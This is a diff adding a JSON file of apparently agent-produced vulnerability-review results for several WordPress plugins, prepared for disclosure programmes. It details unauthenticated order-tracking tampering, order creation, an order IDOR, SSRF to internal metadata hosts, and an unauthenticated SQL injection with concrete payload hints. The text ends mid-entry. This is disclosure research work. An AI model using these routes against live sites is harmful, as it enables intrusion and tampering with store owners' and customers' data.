@@ -1,0 +1,1210 @@
+{
+  "summary": "Parallel engine1 manual code review of WordPress plugins for VDP-class vulns",
+  "agentCount": 20,
+  "logs": [],
+  "result": {
+    "round": "R2",
+    "count": 20,
+    "results": [
+      {
+        "slug": "shipment-tracker-for-woocommerce",
+        "entrypoints_unauth": 28,
+        "findings": [
+          {
+            "vuln_class": "bac_B",
+            "file": "includes/shipping_providers/shiprocket.php",
+            "line": 302,
+            "entry": "unauth",
+            "entry_point": "REST POST /wp-json/bt-sync-shipment-tracking-shiprocket/v1.0.0/webhook_receiver (and sibling provider webhooks)",
+            "sink": "Bt_Sync_Shipment_Tracking_Shipment_Model::save_tracking() -> update_order_meta + do_action('bt_shipment_status_changed')",
+            "summary": "Unauthenticated shipment-tracking manipulation: provider webhook REST endpoints are registered permission_callback => '__return_true' with NO secret/signature verification, letting anyone overwrite the shipment tracking of an arbitrary WooCommerce order chosen by order_id or AWB.",
+            "exploitability": "Attacker fully controls the JSON body. Handler only checks in_array(<provider>, bt_sst_enabled_shipping_providers) and that wc_get_order(order_id) exists, then builds a shipment object from attacker data (init_model: current_status/awb/courier_name/etd/scans all attacker-controlled; delhivery webhook_init_model derives status from $data['Status']['Status'], shiprocket from $data['current_status']) and calls save_tracking(). do_action('bt_shipment_status_changed') side effects: (1) if bt_sst_complete_delivered_orders option is on, status='delivered' transitions the WC order to 'completed' (unauth order-state change, can complete pending/unpaid orders); (2) a customer shipment-notification EMAIL is triggered with attacker-influenced content; (3) customer-visible order notes appended. Needs only an order_id (sequential int, enumerable) OR a known AWB. Endpoints with no secret check: shiprocket, shipmozo (rest.php:102), ship24 (187), ekart (195), delhivery (202), proship (209), courierkaro (225), shipway (233). manual/nimbuspost/xpressbees DO verify a carbon secret with !== and are guarded. Precondition: relevant provider enabled.",
+            "vdp_eligible": "yes-wpscan (unauth broken access control / order data tampering with status+email side effects; Patchstack likely conditional on completed-order setting)",
+            "needs_dynamic": true,
+            "confidence": "high"
+          },
+          {
+            "vuln_class": "bac_B",
+            "file": "includes/class-bt-sync-shipment-tracking-rest-functions.php",
+            "line": 41,
+            "entry": "unauth",
+            "entry_point": "REST POST /wp-json/apex/v1/create-order",
+            "sink": "wc_create_order() / WC_Order_Item_Product add_item() / $order->save()",
+            "summary": "Unauthenticated WooCommerce order creation and line-item injection: apex/v1/create-order is registered permission_callback => '__return_true' with no secret and no provider gate, so anyone can create arbitrary pending orders.",
+            "exploitability": "Attacker POSTs JSON {order:{phone,name,address,...}, amount, 'item name', 'invoice number'}. If a wc-pending order created in the last 30s exists for the given billing_phone, a new attacker-named/priced line item is ADDED to it; otherwise a fresh pending order with fully attacker-controlled billing/shipping fields is created. Enables unauth order/spam flooding and, within the 30s window knowing a victim phone, tampering with a victim's in-progress order. item name/invoice go into add_order_note() (wp_kses_post-filtered on display -> no clean XSS). No CAPTCHA/rate limit.",
+            "vdp_eligible": "yes-wpscan (unauth broken access control on WooCommerce order data)",
+            "needs_dynamic": true,
+            "confidence": "high"
+          },
+          {
+            "vuln_class": "unauth_data_disclosure",
+            "file": "includes/class-bt-sync-shipment-tracking-admin-ajax-functions.php",
+            "line": 189,
+            "entry": "unauth",
+            "entry_point": "wp_ajax_nopriv_bt_get_tracking_data (admin-ajax.php action=bt_get_tracking_data)",
+            "sink": "wp_send_json($resp) returning order status + shipment tracking object",
+            "summary": "Unauthenticated order IDOR / data disclosure: get_tracking_data_from_db is nonce-gated, but the nonce 'bt_get_tracking_data' is minted via wp_nonce_field() inside the PUBLIC shortcode partial bt-sync-shipment-tracking-public-display.php ([bt_shipping_tracking_form]), so any visitor can scrape it and enumerate arbitrary order_id.",
+            "exploitability": "Unauth user loads the public tracking-form page, reads bt_get_tracking_form_nonce from HTML, then POSTs action=bt_get_tracking_data with any order_id (sequential int). Response leaks order existence, order_status, AWB number, courier name, and the shipment tracking object (current_status, current_address/current_pincode/current_country scan location, ETD, tracking link) for ANY order with no ownership/phone check on this path (the phone-last-4 gate exists only in the separate form_2 shortcode). Disclosure is order-status + shipment metadata/PII rather than credentials -> medium impact; clean unauth IDOR over all orders.",
+            "vdp_eligible": "yes-wpscan (unauth sensitive data disclosure / IDOR; not credentials so lower Patchstack priority)",
+            "needs_dynamic": true,
+            "confidence": "high"
+          }
+        ],
+        "cleared": [
+          {
+            "area": "SQL injection (whole plugin)",
+            "why_fp": "No raw SQL in non-vendor code: grep for $wpdb->/->query/->get_results/->prepare returned zero hits. All order lookups use wc_get_orders()/WC_Order_Query with parameterized meta_key/meta_value; AWB passed as meta_value, not concatenated. No injectable ORDER BY/LIMIT/identifier sinks."
+          },
+          {
+            "area": "RCE / file operations / LFI",
+            "why_fp": "All include/require use plugin_dir_path(...) . <static string> — no request data in any include path. No eval/assert/create_function/system/exec/move_uploaded_file/wp_handle_upload with attacker input. custom_coriures_list.json uses a fixed path."
+          },
+          {
+            "area": "PHP Object Injection",
+            "why_fp": "No unserialize()/maybe_unserialize() of request data in non-vendor code. Shipment objects stored in post meta are constructed server-side (init_model); attacker never supplies a serialized string to a reachable gadget."
+          },
+          {
+            "area": "Privilege escalation / core options write",
+            "why_fp": "No set_role/add_cap/wp_insert_user/wp_set_auth_cookie. Every update_option() uses a fixed plugin-internal option name (no attacker-controlled name, no users_can_register/default_role). The one update_user_meta (bt_sst_set_users_list) writes only fixed key 'vendor_pickup_location'."
+          },
+          {
+            "area": "Read-back SSRF (pincode handlers)",
+            "why_fp": "Nonce-gated and outbound target is a fixed courier provider host (shiprocket/delhivery/etc.), not attacker-controlled; only a pincode query value is appended. Response is a delivery estimate, not internal content."
+          },
+          {
+            "area": "Stored XSS via unauth-injected scans",
+            "why_fp": "Attacker-controlled scan entries reach the public tracking template but each field is output through htmlspecialchars() (bt_shipping_tracking_form_2.php:430-486, page_template_second.php), and order notes are wp_kses_post-filtered on display, so no clean script execution confirmed."
+          },
+          {
+            "area": "A-type BAC: logged-in AJAX missing nonce/cap (save_order_awb_number, save_package_dimensions, force_sync_tracking, download_label_pdf, handle_stw_wizard_form_data_save, bt_sst_set_users_list, bt_sst_save_manual_coriure_name, bt_sst_save_new_order_status)",
+            "why_fp": "Reachable only via wp_ajax_ (requires a logged-in session; not nopriv) and they reach plugin-internal option/order-meta writes rather than a core-sensitive sink. Deprioritized A-type. download_label_pdf (any logged-in user pulls any order's shipping label by order_id) is the strongest but still login-gated, so noted not escalated."
+          }
+        ],
+        "notes": "Coverage: SSRF — checked every wp_remote_*/curl path; all outbound destinations are fixed provider API hosts, URL never built from HTTP_HOST or request-controlled host, and the pincode handlers (only ones returning body) hit fixed hosts -> no read-back SSRF. SQLi — no raw $wpdb usage; queries via WC_Order_Query/wc_get_orders with parameterized meta, cleared. XSS — scan/status fields injected via unauth webhook are htmlspecialchars-escaped on the public template and order notes are wp_kses_post-filtered; no confirmed clean XSS. RCE/upload — no dynamic include, no file upload, no unserialize of request data, no code-exec sink; cleared. Primary risk is unauthenticated broken access control: 8 provider webhook REST endpoints (shiprocket/shipmozo/ship24/ekart/delhivery/proship/courierkaro/shipway) have __return_true and NO secret verification, allowing unauth overwrite of any order's shipment tracking with side effects (order->completed when bt_sst_complete_delivered_orders is on, customer email, order notes); plus unauth order creation via apex/v1/create-order; plus an unauth order-IDOR disclosure via nopriv bt_get_tracking_data whose nonce is printed on the public tracking-form shortcode. All three warrant dynamic confirmation in the Docker lab (enable a target provider / place a test order, then hit the endpoints unauthenticated). Residual doubt: whether default/typical configs enable a provider (webhook findings require one enabled) and whether bt_sst_complete_delivered_orders is commonly on (raises the webhook impact from tracking tampering to order-status change)."
+      },
+      {
+        "slug": "block-for-font-awesome",
+        "entrypoints_unauth": 2,
+        "findings": [],
+        "cleared": [
+          {
+            "area": "Settings save / update_option of core-ish flags (block-for-font-awesome.php:258-285)",
+            "why_fp": "The whole POST handler lives inside getbutterfly_fa_build_admin_page, which is only registered via add_options_page(... 'manage_options' ...), AND the write branch is additionally guarded by wp_verify_nonce('save_fa_settings_nonce'). Option names are all hard-coded plugin-internal flags (fa_enqueue_*), never attacker-controlled, and no WP-core option (users_can_register/default_role/admin_email/siteurl) is touched. Not an arbitrary-option-write; requires admin + nonce."
+          },
+          {
+            "area": "Reflected XSS via ?tab= (block-for-font-awesome.php:243)",
+            "why_fp": "$tab = filter_input(INPUT_GET,'tab') is used ONLY in strict === comparisons ($tab==='dashboard' / 'help') to toggle a CSS class and choose a branch; it is never echoed back into the page. Page is also manage_options-gated. No reflection sink."
+          },
+          {
+            "area": "Block render callback getbutterfly_fa_render (block/index.php:115-141) — stored XSS via block attributes",
+            "why_fp": "faClass/faAlign/faSize are esc_attr()'d into class attributes; faLink is sanitize_url() + FILTER_SANITIZE_URL (esc_url_raw strips \" < > and neutralizes javascript: protocol) before going into href; faColor is esc_attr()'d into style=\"color:...\". No attribute-breakout is possible. Attributes are only settable by Contributor+ authoring the post, and the block-renderer REST endpoint requires edit_posts. Worst case is CSS-property injection into style via faColor within one's own post — not JS execution, not a privilege boundary crossing. Not VDP-eligible."
+          },
+          {
+            "area": "Shortcode [fa]/[icon] render (block/index.php:67-105)",
+            "why_fp": "[fa] path esc_attr()'s the class attribute; [icon] path runs prefix/name through sanitize_html_class() and esc_attr()'s the fallback class. Output is <i class=\"...\"></i> with fully escaped value. Shortcode content is authored by Contributor+, and output is escaped regardless. No injection."
+          },
+          {
+            "area": "External URL enqueue — fa_enqueue_kit / fa_external_css as script/style src (block-for-font-awesome.php:96,123,183)",
+            "why_fp": "These are enqueued as browser-loaded <script src>/<link href>, not fetched server-side, so no SSRF. Their values are written only through the manage_options+nonce settings save (sanitize_url), i.e. admin-controlled; an admin can already add arbitrary scripts. Not a privilege escalation or unauth issue."
+          },
+          {
+            "area": "global $wpdb in admin page (block-for-font-awesome.php:256)",
+            "why_fp": "$wpdb is declared but never used for any query anywhere in the plugin — no ->query/->get_*/->prepare calls exist. No SQL sink present; no SQLi."
+          }
+        ],
+        "notes": "Full manual review of all 4 PHP files (~675 LoC). Entry points: add_action('init') registering block getbutterfly/font-awesome (render_callback getbutterfly_fa_render) + two public shortcodes [fa]/[icon] (getbutterfly_fa_block_render); one admin options page (getbutterfly_fa_build_admin_page). NO wp_ajax_/wp_ajax_nopriv_, NO admin_post(_nopriv), NO register_rest_route, NO custom forms. Per-class: SQLi — none; the only $wpdb is unused and there are zero SQL queries in the plugin (all persistence via update_option/add_option/delete_option with hard-coded option names). RCE/POI — none; no eval/system/exec/preg_replace-e/create_function/call_user_func and no unserialize/maybe_unserialize anywhere, so no gadget reachability to assess. File upload/read/delete — none; no $_FILES, fopen/fwrite/unlink/rename/copy/move_uploaded_file, include of dynamic paths. SSRF — none of read-back or blind kind; the plugin performs zero server-side HTTP (no wp_remote_*/curl_*/fsockopen/file_get_contents('http')); external URLs are only enqueued as browser-side <script>/<link>. XSS — the only user-influenced output sinks are the block render callback and the two shortcodes; all values are escaped (esc_attr for class/style, sanitize_url+FILTER_SANITIZE_URL for href, sanitize_html_class for icon prefix/name), inputs are Contributor+-authored, and no attribute breakout is achievable. Privilege escalation / options write / auth bypass — the single state-changing path (settings save) is double-gated by manage_options + nonce and only writes plugin-internal fa_* flags (no set_role/add_cap/wp_insert_user/wp_set_auth_cookie, no core option). Residual doubt: low. The only borderline item is CSS-property injection via the esc_attr'd faColor into style=\\\"color:...\\\" by a Contributor authoring their own block — no JS execution, no privilege boundary crossed, not VDP-eligible. Conclusion: no unauth or low-priv exploitable vulnerability; findings=[]. No dynamic verification warranted."
+      },
+      {
+        "findings": [],
+        "slug": "youtube-playlist-player",
+        "entrypoints_unauth": 0,
+        "cleared": [
+          {
+            "area": "SSRF via yt_feed shortcode -> ytpp_get_channel_videos() wp_remote_get (functions.php:144)",
+            "why_fp": "Destination host is HARDCODED to https://www.googleapis.com/youtube/v3/search. Attacker (shortcode author) controls only the channelId query param, URL-encoded via add_query_arg. No control over scheme/host/path, so no SSRF. Referer header is home_url(), not attacker-controlled. Also uses wp_remote_get, not raw curl. Response body is JSON-decoded and only video titles/thumbnails are extracted."
+          },
+          {
+            "area": "XSS via yt_playlist / yt_playlist_v3 shortcode attributes mainid/vdid (functions.php:57-58, 98-99, 111-112)",
+            "why_fp": "Both mainid and vdid pass through esc_attr(sanitize_text_field(...)) and are placed inside double-quoted HTML attributes (rel=, src=, data-mainid=, data-vdid=, data-playlist=). esc_attr encodes quotes/angle-brackets/ampersand, preventing attribute breakout. The values sit in a path segment after a fixed https://www.youtube.com/embed/ prefix, so the URL scheme/host cannot be altered. No unquoted or JS/URL-scheme context. Not injectable."
+          },
+          {
+            "area": "Reflected XSS via $_GET['tab'] on settings page (settings.php:12)",
+            "why_fp": "tab is sanitized with sanitize_text_field(wp_unslash()) and is NEVER echoed directly -- it is only used in string equality comparisons (=== 'dashboard'), whose boolean result ('nav-tab-active' or '') is echoed. The raw value never reaches output. Additionally the whole ytpp_settings render callback is gated behind the manage_options options page, so it is admin-only."
+          },
+          {
+            "area": "XSS via data-apikey in ytpp_apiplayer_show (functions.php:97,111)",
+            "why_fp": "get_option('ytppYouTubeApi') is output with sanitize_text_field() but NOT esc_attr(), so a stored double-quote could break the attribute. However the value is written only via the manage_options-gated, nonce-protected settings form (settings.php:94-99). This is admin-only stored self-XSS crossing no privilege boundary (an admin already has unfiltered_html/theme-editor); not VDP-eligible. Noted, not a finding."
+          },
+          {
+            "area": "Arbitrary option write / CSRF on settings save (settings.php:50-62, 94-102)",
+            "why_fp": "Both update_option blocks are guarded by wp_verify_nonce('yypp_save_settings') AND current_user_can('manage_options'). All written options are plugin-internal (ytpp_rel/info/controls/privacy/iframe_fix) or the API key -- no WP-core options (users_can_register, default_role, etc.). Values are intval() or sanitize_text_field(). No CSRF (nonce present), no unauth path, no core-option control."
+          },
+          {
+            "area": "SQLi -- global $wpdb at settings.php:7",
+            "why_fp": "global $wpdb is declared but never used anywhere in the plugin. There is not a single $wpdb->query/get_results/get_var/prepare call, nor any raw SQL string, in any file. Zero SQL surface."
+          },
+          {
+            "area": "Client-side DOM XSS in ytpp-main.js ytCreatePlaylist() innerHTML+= with unescaped snippet.title",
+            "why_fp": "Out of server-side scope: the injected value is a video title fetched client-side from Google's own YouTube Data API for video IDs the content author supplied in vdid. It is not reachable via any request to the WordPress site and is not attacker-injectable through the plugin's PHP. No server-side sink."
+          }
+        ],
+        "notes": "Full manual review of all 4 PHP files (374 LOC total). Attack surface is ONLY 3 shortcodes (yt_playlist, yt_playlist_v3, yt_feed) + 1 manage_options admin settings page. NO wp_ajax(_nopriv), NO register_rest_route, NO admin_post(_nopriv), NO init hooks -> 0 unauth-reachable entry points (shortcodes require Contributor+ to place, and comments don't run shortcodes by default). No quarantined/_vendor_ agent-instruction files present. Per-class: SSRF = checked, 1 wp_remote_get but destination host hardcoded to googleapis.com, attacker controls only a URL-encoded query param -> not SSRF, and it is read-back-free anyway (only titles/thumbnails extracted). SQLi = checked, zero SQL / $wpdb unused. XSS = checked, all shortcode outputs use esc_attr/esc_url in quoted attribute contexts; $_GET['tab'] sanitized and never echoed; only residual is admin-only self-XSS via unescaped data-apikey (admin-set option) which crosses no privilege boundary. RCE/POI = checked, no eval/system/exec/unserialize/dynamic include, no bundled gadget libs. File upload/delete/read = checked, no $_FILES / file_put_contents / unlink / fopen / dynamic file_get_contents. Privesc = checked, no set_role/add_cap/update_user_meta/wp_insert_user. Option writes fully guarded by nonce + current_user_can('manage_options') and touch no WP-core options. Changelog confirms progressive hardening (4.7.2 unslash/sanitize, 4.8.0 escape feed output + replace file_get_contents with wp_remote_get). Conclusion: no real, exploitable, VDP-eligible vulnerability found. Nothing needs dynamic confirmation. Residual doubt: low."
+      },
+      {
+        "slug": "import-external-attachments",
+        "entrypoints_unauth": 0,
+        "findings": [
+          {
+            "vuln_class": "bac_B",
+            "file": "platforms/wordpress/plugins/import-external-attachments/ajax.php",
+            "line": 52,
+            "entry": "subscriber",
+            "entry_point": "wp_ajax_external_image_import_all_ajax",
+            "sink": "external_image_import_images() -> wp_update_post (import-external-attachments.php:214) + download_url (import-external-attachments.php:235) + media_handle_sideload (:251)",
+            "summary": "The import AJAX handler has its capability check commented out and no nonce, so any authenticated user (subscriber+) can force the server to fetch external URLs and rewrite the post_content of an arbitrary post ID.",
+            "exploitability": "Attacker controls import_images_post via intval($_POST['import_images_post']). The intended guard external_images_verify_permission() is commented out at ajax.php:53, so no current_user_can check runs; wp_ajax_ (no nopriv) requires only a logged-in session. The handler calls external_image_import_images($post_id, true) with force=true, which explicitly skips the wp_verify_nonce, $pagenow, and $_POST['import_external_images'] gates (import-external-attachments.php:181-188). Effect: for any chosen post it extracts external image/doc URLs, server-side downloads them (download_url = wp_remote_get, no SSRF validation), creates attachments, and calls wp_update_post to overwrite that post's content (URL replacement). No nonce also makes it CSRF-able against an admin. Guards present: none on this path beyond bare login.",
+            "vdp_eligible": "yes-patchstack (broken access control / missing authorization reaching SSRF + arbitrary post modification; commented-out cap check is a definitive code defect)",
+            "needs_dynamic": true,
+            "confidence": "high"
+          },
+          {
+            "vuln_class": "ssrf_readback",
+            "file": "platforms/wordpress/plugins/import-external-attachments/import-external-attachments.php",
+            "line": 235,
+            "entry": "contributor",
+            "entry_point": "wp_ajax_external_image_import_all_ajax -> external_image_sideload",
+            "sink": "download_url($file) [wp_remote_get; no wp_safe_remote_get / wp_http_validate_url]",
+            "summary": "download_url() fetches URLs parsed from a chosen post's content with no SSRF protection; a contributor can plant an internal-host URL in a draft and trigger a server-side request whose body may be recovered via the created attachment.",
+            "exploitability": "URL is taken from the target post's post_content and must match /[^?]+\\.(jpg|jpeg|gif|png|pdf|doc|docx)/i and be external to siteurl. A contributor (can create drafts) plants e.g. http://169.254.169.254/x/foo.jpg or an internal service URL ending in an allowed extension, then triggers finding-1's unauth-of-cap handler on their own post id. download_url uses wp_remote_get (not wp_safe_remote_get), so private/link-local IPs are reachable. Read-back: the fetched body is stored as a media attachment whose public URL is written back into the post the contributor can view; however media_handle_sideload runs WP file-type validation (tight for image extensions, looser for pdf/doc), constraining reliable body exfiltration. Without a valid file the SSRF is blind (out of primary scope). Preconditions: contributor role to control the URL (subscriber can only hit existing posts = blind).",
+            "vdp_eligible": "yes-patchstack (SSRF via unsanitized download_url); note read-back is constrained by media validation, blind portion may be de-scoped by some venues",
+            "needs_dynamic": true,
+            "confidence": "medium"
+          },
+          {
+            "vuln_class": "bac_B",
+            "file": "platforms/wordpress/plugins/import-external-attachments/ajax.php",
+            "line": 33,
+            "entry": "subscriber",
+            "entry_point": "wp_ajax_external_image_get_backcatalog_ajax",
+            "sink": "external_image_get_backcatalog() -> get_posts + json_encode",
+            "summary": "The backcatalog AJAX handler has no capability or nonce check, letting any authenticated user enumerate the IDs of posts/pages that contain external attachments.",
+            "exploitability": "wp_ajax_ handler (login required, no nopriv) with no current_user_can and no nonce. Returns a JSON list of post/page IDs whose content contains external media. get_posts uses default status (publish), so the disclosed IDs are largely public content; sensitivity is low. No sensitive sink beyond ID enumeration.",
+            "vdp_eligible": "no (low-value information disclosure of published-content IDs; unlikely to be accepted)",
+            "needs_dynamic": false,
+            "confidence": "high"
+          }
+        ],
+        "cleared": [
+          {
+            "area": "SQL injection",
+            "why_fp": "external_image_import_all_ajax declares global $wpdb but never uses it; all data access is via get_post/get_posts/get_option/update_option/wp_update_post with integer-cast IDs. No dynamic SQL string built from request input anywhere in the plugin."
+          },
+          {
+            "area": "RCE / PHP Object Injection",
+            "why_fp": "No eval/assert/system/preg_replace(/e) and no unserialize() of any request-derived data. No bundled gadget library. download_url content is written to disk as an attachment, never executed or unserialized."
+          },
+          {
+            "area": "Arbitrary file upload",
+            "why_fp": "media_handle_sideload forces the filename to basename of a regex match ending in jpg/jpeg/gif/png/pdf/doc/docx and runs WP's default mime/type validation; no custom 'mimes' allowing php, no attacker-controlled destination dir. Files land in wp_upload_dir with a non-executable extension."
+          },
+          {
+            "area": "Core options write / privesc",
+            "why_fp": "update_option calls (import-external-attachments.php:438-439) write only plugin-internal options external_image_whichimgs/external_image_excludes, values esc_html'd, on the add_media_page screen gated by edit_theme_options. No update_option on users_can_register/default_role, no set_role/add_cap/wp_insert_user, so no privilege escalation."
+          },
+          {
+            "area": "Stored/Reflected XSS",
+            "why_fp": "import_external_images_per_post echoes image URLs unescaped (line 137) but the src regex stops at quotes/> so no attribute breakout, and it renders only on the admin post-edit screen for the post's own author (self-context). import_all_ajax reflects post_title into the JSON response consumed by the triggering user's own DOM, not a cross-user stored sink."
+          }
+        ],
+        "notes": "Five-class coverage: (SSRF) download_url at import-external-attachments.php:235 uses wp_remote_get with NO wp_safe_remote_get/validate_url — genuine SSRF vector reachable via the cap-less AJAX handler; reported as ssrf_readback with an honest caveat that read-back depends on bypassing media_handle_sideload validation and blind SSRF is otherwise out of primary scope (needs_dynamic). (SQLi) none — $wpdb unused, no dynamic query; cleared. (XSS) only admin self-context / URL-only echo behind a quote-stopping regex; cleared. (RCE/POI) no eval/exec and no unserialize of request data, no gadget chain; cleared. (upload) media_handle_sideload with WP default mimes + regex-forced image/doc extension, no php, fixed dest; cleared. Primary defect is a definitive Broken Access Control: external_images_verify_permission() is commented out (ajax.php:53) and force=true bypasses the only nonce gate, so a subscriber can drive download_url (SSRF) + wp_update_post (arbitrary post content rewrite) + media_handle_sideload on any post ID. Residual doubt: exact WP file-validation behavior for the SSRF read-back and whether the arbitrary-post rewrite counts as high enough impact for a given venue — both resolvable dynamically in the Docker lab (subscriber cookie vs admin-ajax, target an admin-owned post, observe content rewrite + outbound fetch to a lab-controlled internal host)."
+      },
+      {
+        "findings": [],
+        "slug": "waka-bulk-page",
+        "entrypoints_unauth": 0,
+        "cleared": [
+          {
+            "area": "Reflected XSS in $message_ko error notice (class-waka-bulk-page-admin.php:172, echoed at ~line 195)",
+            "why_fp": "$page['name'] from $_POST['wbp-page'][$id]['name'] is concatenated into __() and echoed unescaped when wp_insert_post() returns 0. But reaching it requires manage_options (add_pages_page cap gate + explicit current_user_can check at line 92) AND a valid 'wbp_submit' nonce that is minted only on this same admin-only page. No lower-privilege page prints the nonce, so no inversion and no CSRF. Effectively self-XSS by a full administrator, who can already run arbitrary HTML/JS in wp-admin. No privilege boundary crossed; not VDP-eligible."
+          },
+          {
+            "area": "update_option('wbp_preferred_status', $_POST['wbp-status']) at line 132",
+            "why_fp": "Option NAME is hardcoded (plugin-internal flag), not attacker-controlled; only the value is. Not a WP-core option (users_can_register/default_role/etc.). Requires manage_options + valid nonce. No arbitrary-option-write primitive and no privilege escalation."
+          },
+          {
+            "area": "wp_insert_post with post_status=$page['status'] and page_template=$page['template'] (lines 155-169)",
+            "why_fp": "All params are admin-controlled but require manage_options + nonce; admins can already create pages/set templates via core. page_template only stores _wp_page_template meta (validated against theme on render) - no arbitrary file inclusion. Not a vuln."
+          },
+          {
+            "area": "wp_create_nav_menu($menuName) / set_theme_mod('nav_menu_locations',...) from $_POST['menu_name']/$_POST['create_menu'] (lines 115-127)",
+            "why_fp": "Admin-only (manage_options) + nonce-gated menu creation and theme_mod write; capabilities an administrator already holds. No injection sink; wp_create_nav_menu sanitizes the name. Not a boundary crossing."
+          },
+          {
+            "area": "SQLi / SSRF / POI / RCE / file-upload sweep across all PHP",
+            "why_fp": "grep confirms zero $wpdb/raw SQL, zero unserialize, zero curl_*/wp_remote_*/file_get_contents(http), zero $_FILES/move_uploaded_file/unlink, zero eval/system/exec/dynamic include. None of these sink classes exist anywhere in the plugin."
+          }
+        ],
+        "notes": "waka-bulk-page 1.0.3 is a minimal admin-only plugin (Pages -> Add multiple pages). Single input processor: Waka_Bulk_Page_Admin::menu_page() (includes/class-waka-bulk-page-admin.php). It is triple-gated: (1) add_pages_page registers it with the 'manage_options' capability so WP won't render the callback for non-admins; (2) the callback re-checks current_user_can('manage_options') and exit()s otherwise; (3) all mutating logic is behind wp_verify_nonce(_wpnonce,'wbp_submit') with a correct strict `false ===` comparison. The nonce is minted (wp_nonce_field('wbp_submit')) only on that same admin-only page, so there is NO lower-privilege/public page that leaks it -> no nonce inversion, no CSRF path. entrypoints_unauth=0 (no wp_ajax_nopriv_, admin_post_nopriv, REST routes, shortcodes, public forms, or input-processing init hooks; the only hooks are plugins_loaded/admin_enqueue_scripts/admin_menu/plugin_action_links, none of which read request input dangerously).\n\nFive-class coverage:\n- SQLi: CLEAR. No $wpdb and no raw SQL anywhere; all DB access via core APIs (get_post, wp_insert_post, update_option, wp_create_nav_menu, wp_update_nav_menu_item). No ORDER BY/LIMIT/identifier/IN() concatenation.\n- SSRF: CLEAR. No curl_*, no wp_remote_*, no fsockopen/file_get_contents(http). No outbound HTTP at all.\n- XSS: One reflected sink ($message_ko echoes unescaped $_POST page name on insert failure) but admin-only + nonce-gated = self-XSS, no boundary crossed, not VDP-eligible (documented in cleared).\n- RCE / POI: CLEAR. No unserialize of request data, no eval/system/exec/call_user_func, no dynamic include/require. page_template meta is validated by core on render, not a file-include primitive.\n- File upload/delete/read: CLEAR. No $_FILES, move_uploaded_file, unlink, fopen, or file reads of request-controlled paths.\n\nPrivesc/options-write/auth-bypass: CLEAR. update_option uses a hardcoded internal option name (only value is controlled); no set_role/add_cap/wp_insert_user/update_user_meta wp_capabilities/wp_set_auth_cookie. Residual doubt: none material - the plugin's entire surface sits behind manage_options + a correctly-scoped nonce, so nothing an attacker below administrator can reach. No dynamic verification warranted. findings=[]."
+      },
+      {
+        "findings": [
+          {
+            "vuln_class": "unauth_sqli",
+            "file": "public/class-beautiful-taxonomy-filters-public.php",
+            "line": 320,
+            "entry": "unauth",
+            "entry_point": "wp_ajax_nopriv_update_filters_callback (admin-ajax.php action=update_filters_callback)",
+            "sink": "$sql_joins[] raw interpolation of $taxonomy into SQL identifier, executed by $wpdb->get_results($sql) at line 368",
+            "summary": "Unauthenticated SQL injection: attacker-controlled selects[N][taxonomy] is only sanitize_text_field()'d (which does not remove SQL metacharacters) then interpolated raw as a table-alias identifier into the term-count query. The wrapping $wpdb->prepare() only fills %s/%d placeholders and does not escape the already-interpolated alias.",
+            "exploitability": "Attacker controls $_REQUEST['selects'][N]['taxonomy'] (line 287/308). Reaches the sink when selects[N][term] is non-empty (send term=1) and a valid taxonomies[]=category is supplied so the base query's IN(...) list is non-empty and syntactically valid. The only guard is wp_verify_nonce($nonce,'update_btf_selects_security') at line 282 -- but that nonce is minted via wp_create_nonce() and printed as data-nonce on every BTF filter dropdown rendered on PUBLIC post-type archive pages (modify_select_elements, line 511), so any anonymous visitor scrapes it from the HTML and replays it (nonce != authorization). Injection sits in a bare identifier position (`as {tax}_term_relationship ... {tax}_term_relationship.object_id`), so no quote breakout is needed; survives WP magic quotes because the value is wp_unslash'd and sanitize_text_field leaves quotes/parens/commas/keywords intact (only strips `<`, tags, %XX octets, collapses whitespace -- use /**/ as whitespace). No taxonomy_exists() validation. Time-based blind (SLEEP) is directly observable.",
+            "vdp_eligible": "yes-patchstack",
+            "needs_dynamic": true,
+            "confidence": "high"
+          }
+        ],
+        "cleared": [
+          {
+            "area": "catch_filter_values (public.php:390) nonce-gated $_POST handler on template_include",
+            "why_fp": "Nonce Beutiful-taxonomy-filters-do-filter is public (wp_nonce_field on the form) so it is unauth-reachable, but the only sink is building a URL passed through esc_url_raw() then wp_redirect(); post_type is validated with post_type_exists() and terms go through get_term(). No injectable/sensitive sink -- redirect only."
+          },
+          {
+            "area": "Walker start_el $_GET usage (walker.php:99)",
+            "why_fp": "$_GET values are only compared ($get_single == $category->term_id) to decide selected=\"selected\"; the request value itself is never echoed into $output. No reflected XSS."
+          },
+          {
+            "area": "append_get_parameters (public.php:194)",
+            "why_fp": "$_GET key/value are sanitize_text_field()'d and the assembled URL is esc_url_raw()'d before wp_redirect. No injection."
+          },
+          {
+            "area": "public-display.php / info-display.php output",
+            "why_fp": "All dynamic values (post_type, taxonomy labels, term names, counts) are emitted through esc_html/esc_attr/esc_url; term/taxonomy data comes from the DB via get_terms/get_taxonomy, not from request. No XSS."
+          },
+          {
+            "area": "Sibling params in update_filters_callback: $post_type, $taxonomies, $term_ids, $all_other_terms",
+            "why_fp": "$post_type bound via %s in prepare; $taxonomies only feed WP_Term_Query; term ids go through array_map('absint',...) and %d placeholders; $all_other_terms is implode of absint'd ids. Only $select['taxonomy'] is unescaped."
+          },
+          {
+            "area": "admin update_option calls (admin.php:133/143) and Settings API",
+            "why_fp": "Only writes the plugin-internal beautiful_taxonomy_filters_version flag on admin-side upgrade; settings are saved via register_setting behind manage_options. No attacker-controlled core-option write; admin-gated (A-type, deprioritized)."
+          }
+        ],
+        "notes": "Five-class coverage: SQLi -> CONFIRMED unauth SQLi via selects[N][taxonomy] interpolated as a raw SQL identifier (the finding); high confidence, worth a time-based-blind dynamic confirm. SSRF -> none: grep found no wp_remote_*/curl_*/fsockopen/file_get_contents('http')/wp_safe_remote in the entire plugin, so no outbound-fetch surface at all. XSS -> none found: every request-derived output path is esc_html/esc_attr/esc_url; the walker's $_GET is compared to term_id (selected state) but never echoed. RCE/POI -> none: no unserialize(), no eval(), no dynamic include/require of request data, no call_user_func on request input; only static require_once of bundled files. Upload -> none: plugin has no file-upload handling ($_FILES/wp_handle_upload absent). Residual doubt: the SQLi payload must keep the whole query syntactically valid across the TWO occurrences of {$taxonomy} (alias line + ON line) and inside the outer prepare (avoid % and <), which raises payload-crafting effort but does not affect exploitability -- boolean/time-based blind is achievable. Nonce-inversion (public data-nonce at line 511) is the load-bearing claim for the unauth classification and is verified in source.",
+        "slug": "beautiful-taxonomy-filters",
+        "entrypoints_unauth": 4
+      },
+      {
+        "slug": "thesis-openhook",
+        "entrypoints_unauth": 8,
+        "findings": [
+          {
+            "vuln_class": "csrf_to_write",
+            "file": "inc/admin.php",
+            "line": 309,
+            "entry": "authed_admin",
